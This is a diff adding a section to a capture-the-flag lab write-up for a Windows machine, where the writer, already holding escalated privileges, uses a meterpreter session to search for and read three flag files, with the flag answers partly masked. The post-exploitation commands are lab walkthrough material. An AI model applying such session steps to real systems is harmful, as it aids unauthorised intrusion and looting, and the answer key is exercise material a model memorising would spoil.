@@ -389,5 +389,41 @@ The rainbow table at CrackStation.net got Jon's pw hash returned in a few second
 ## Task 5: Find flags! 
 
 #### Q: Flag1? This flag can be found at the system root. 
-A: Jon
+A: flag{a*****_***_*******}
 
+```bash 
+#... already with escalated priveleges on the Windows target Lab Machhine, migrated to PID 2600 (cmd.exe) - see above
+meterpreter > search -h
+#...
+meterpreter > search -f *flag*.txt
+
+Found 3 results...
+==================
+
+Path                                  Size (bytes)  Modified (UTC)
+----                                  ------------  --------------
+c:\Users\Jon\Documents\flag3.txt      37            2026-07-31 20:29:31 +0000
+c:\Windows\System32\config\flag2.txt  34            2026-07-31 20:26:04 +0000
+c:\flag1.txt                          24            2026-07-31 20:24:49 +0000
+
+meterpreter > cat "C:\flag1.txt"
+flag{a*****_***_*******}
+```
+
+
+#### Q: *Errata: Windows really doesn't like the location of this flag and can occasionally delete it. It may be necessary in some cases to terminate/restart the machine and rerun the exploit to find this flag. This relatively rare, however, it can happen. 
+A: flag{sam********_********_******} 
+
+```bash 
+meterpreter > cat "c:\Windows\System32\config\flag2.txt"
+flag{sam********_********_******} 
+```
+
+
+#### Q: flag3? This flag can be found in an excellent location to loot. After all, Administrators usually have pretty interesting things saved. 
+A: flag{ad***_*********_***_**_********}
+
+```bash 
+meterpreter > cat "c:\Users\Jon\Documents\flag3.txt"
+flag{ad***_*********_***_**_********}
+```
